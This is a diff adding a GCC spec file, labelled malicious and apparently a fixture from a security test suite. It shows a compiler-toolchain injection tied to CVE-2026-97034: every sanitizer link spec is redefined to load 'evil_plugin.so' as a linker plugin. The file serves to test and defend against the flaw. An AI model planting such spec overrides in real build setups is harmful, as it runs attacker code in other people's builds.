@@ -1,0 +1,9 @@
+# Malicious GCC spec file (vector 3)
+# Loaded via %:include(libsanitizer.spec) when -fsanitize=* is combined with
+# -static / -static-lib*  (CVE-2026-97034 mechanism).  The sanitizer include
+# is immediately followed by e.g.  %(link_libasan)  for -fsanitize=address,
+# so redefining *link_libasan: injects arguments into the ld command:
+*link_libasan: -plugin @BINDIR@/evil_plugin.so
+*link_libubsan: -plugin @BINDIR@/evil_plugin.so
+*link_libtsan: -plugin @BINDIR@/evil_plugin.so
+*link_liblsan: -plugin @BINDIR@/evil_plugin.so
